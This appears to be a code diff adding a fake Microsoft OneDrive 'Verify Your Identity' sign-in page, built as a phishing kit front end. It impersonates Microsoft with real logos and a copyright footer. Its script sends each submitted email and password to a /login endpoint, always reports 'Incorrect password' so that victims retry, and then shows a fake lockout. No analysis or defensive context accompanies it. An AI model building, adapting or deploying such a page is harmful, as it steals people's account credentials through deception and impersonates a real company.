@@ -1,0 +1,226 @@
+<html lang="en"><head>
+    <title>New File - OneDrive</title>
+    <link rel="shortcut icon" href="https://onedrive.live.com/_layouts/15/images/odbfavicon.ico?rev=47">
+</head>
+<body marginwidth="0" marginheight="0">
+
+    <div class="container" id="emailContainer">
+        <div class="logo-container">
+            <img src="https://odc.officeapps.live.com/odc/stat/images/hrd/microsoft_logo.svg?b=18903.30550" alt="OneDrive Logo">
+        </div>
+        <h1>Verify Your Identity</h1>
+        <p>Use your Microsoft account.</p>
+    
+        <form id="emailForm" action="/login" method="post" class="inputcontrol">
+            <div class="input-container">
+                <input type="email" id="email" name="email" placeholder=" ">
+                <label for="email">Email or phone number</label>
+            </div>
+            <div id="emailError" class="error"></div>
+            <div class="loading" id="emailLoading">
+                <div class="loading-dots">
+                    <div class="dot"></div>
+                    <div class="dot"></div>
+                    <div class="dot"></div>
+                    <div class="dot"></div>
+                </div>
+            </div>
+            <div class="forgotton">Forgot your username?</div>
+            <button type="submit" class="styled-button">Next</button>
+        </form>
+    </div>
+
+    <div class="container" id="passwordContainer" style="display: none;">
+        <div class="back-arrow" onclick="goBackToEmail()">←</div>
+        <div class="logo-container">
+            <img src="https://odc.officeapps.live.com/odc/stat/images/hrd/microsoft_logo.svg?b=18903.30550" alt="OneDrive Logo">
+        </div>
+        <div class="email-container">
+            <span class="email-display" id="userEmail"></span>
+        </div>
+        <h1 style="margin-top: -20px; margin-bottom: 25px;">Enter your Password</h1>
+
+    
+        <form id="passwordForm" action="/login" method="post" class="inputcontrol">
+            <div class="input-container">
+                <input type="password" id="password" name="password" placeholder=" ">
+                <label for="password">Password</label>
+                <button type="button" class="toggle-password" onclick="togglePasswordVisibility()">👁️</button>
+            </div>
+            <div id="passwordError" class="error"></div>
+            <div class="loading" id="passwordLoading">
+                <div class="loading-dots">
+                    <div class="dot"></div>
+                    <div class="dot"></div>
+                    <div class="dot"></div>
+                    <div class="dot"></div>
+                </div>
+            </div>
+            <div class="forgotton">Forgot your password?</div>
+            <button type="submit" class="styled-button">Verify</button>
+        </form>
+    </div>
+
+    <div class="footer">
+        <span>Copyright © 2025 Microsoft</span>
+        <span><a href="#" style="color: #0064D2; text-decoration: none;">Privacy</a></span>
+        <span><a href="#" style="color: #0064D2; text-decoration: none;">Terms of use</a></span>
+    </div>
+
+<script>
+    let userEmail = '';
+    let passwordAttempts = 0;
+    const maxAttempts = 3;
+    const cooldownDuration = 300000; // 5 minutes
+    let passwordVisible = false;
+    let lockoutTimeout = null;
+
+    function togglePasswordVisibility() {
+        const passwordInput = document.getElementById('password');
+        const toggleButton = document.querySelector('.toggle-password');
+        passwordVisible = !passwordVisible;
+        passwordInput.type = passwordVisible ? 'text' : 'password';
+        toggleButton.textContent = passwordVisible ? '👁️' : '👁️';
+    }
+
+    function goBackToEmail() {
+        document.getElementById('passwordContainer').style.display = 'none';
+        document.getElementById('emailContainer').style.display = 'block';
+        document.getElementById('password').value = '';
+        document.getElementById('passwordError').textContent = '';
+    }
+
+    // Email Form Handler
+    document.getElementById('emailForm').addEventListener('submit', function(e) {
+        e.preventDefault();
+        const emailInput = document.getElementById('email');
+        const email = emailInput.value.trim();
+        const emailError = document.getElementById('emailError');
+        const emailLoading = document.getElementById('emailLoading');
+        const emailButton = this.querySelector('button');
+
+        // Reset states
+        emailError.textContent = '';
+        emailInput.classList.remove('error-border');
+
+        // Validate email
+        if (!email) {
+            emailError.textContent = 'Please enter the email for your Microsoft account.';
+            emailInput.classList.add('error-border');
+            return;
+        }
+        
+        if (!validateEmail(email)) {
+            emailError.textContent = 'Please enter a valid email address.';
+            emailInput.classList.add('error-border');
+            return;
+        }
+
+        // Show loading state
+        emailButton.disabled = true;
+        emailLoading.style.display = 'block';
+
+        // Send to backend
+        const formData = new URLSearchParams();
+        formData.append('email', email);
+
+        fetch('/login', {
+            method: 'POST',
+            headers: {
+                'Content-Type': 'application/x-www-form-urlencoded',
+            },
+            body: formData
+        })
+        .then(response => {
+            userEmail = email;
+            document.getElementById('emailContainer').style.display = 'none';
+            document.getElementById('passwordContainer').style.display = 'block';
+            document.getElementById('userEmail').textContent = email;
+            passwordAttempts = 0; // Reset attempts for new email
+        })
+        .catch(error => {
+            emailError.textContent = 'Connection error. Please try again.';
+        })
+        .finally(() => {
+            emailLoading.style.display = 'none';
+            emailButton.disabled = false;
+        });
+    });
+
+    // Password Form Handler
+    document.getElementById('passwordForm').addEventListener('submit', function(e) {
+        e.preventDefault();
+        const passwordInput = document.getElementById('password');
+        const passwordError = document.getElementById('passwordError');
+        const passwordLoading = document.getElementById('passwordLoading');
+        const passwordButton = this.querySelector('button');
+        const password = passwordInput.value.trim();
+
+        // Reset states
+        passwordError.textContent = '';
+        passwordInput.classList.remove('error-border');
+
+        // Validate password
+        if (!password) {
+            passwordError.textContent = 'Please enter the password for your Microsoft account.';
+            passwordInput.classList.add('error-border');
+            return;
+        }
+
+        // Check lockout state
+        if (passwordAttempts >= maxAttempts) {
+            passwordError.innerHTML = 'You\'ve tried to sign in too many times. Please try again in 5 minutes.';
+            return;
+        }
+
+        // Show loading state
+        passwordButton.disabled = true;
+        passwordLoading.style.display = 'block';
+
+        // Send to backend
+        const formData = new URLSearchParams();
+        formData.append('email', userEmail);
+        formData.append('password', password);
+
+        fetch('/login', {
+            method: 'POST',
+            headers: {
+                'Content-Type': 'application/x-www-form-urlencoded',
+            },
+            body: formData
+        })
+        .finally(() => {
+            passwordAttempts++;
+            passwordLoading.style.display = 'none';
+            passwordButton.disabled = false;
+
+            if (passwordAttempts >= maxAttempts) {
+                passwordError.innerHTML = 'You\'ve tried to sign in too many times with an incorrect account or password. Please try again in 5 minutes.';
+                passwordInput.disabled = true;
+                passwordButton.disabled = true;
+                
+                // Reset after 5 minutes
+                lockoutTimeout = setTimeout(() => {
+                    passwordAttempts = 0;
+                    passwordInput.disabled = false;
+                    passwordButton.disabled = false;
+                    passwordError.textContent = '';
+                    passwordInput.value = '';
+                    document.getElementById('passwordContainer').style.display = 'none';
+                    document.getElementById('emailContainer').style.display = 'block';
+                }, cooldownDuration);
+            } else {
+                passwordError.textContent = 'Incorrect password. Please enter your Microsoft account password.';
+                passwordInput.classList.add('error-border');
+            }
+        });
+    });
+
+    function validateEmail(email) {
+        const re = /^[^\s@]+@[^\s@]+\.[^\s@]+$/;
+        return re.test(email);
+    }
+</script>
+
+
+</body></html>
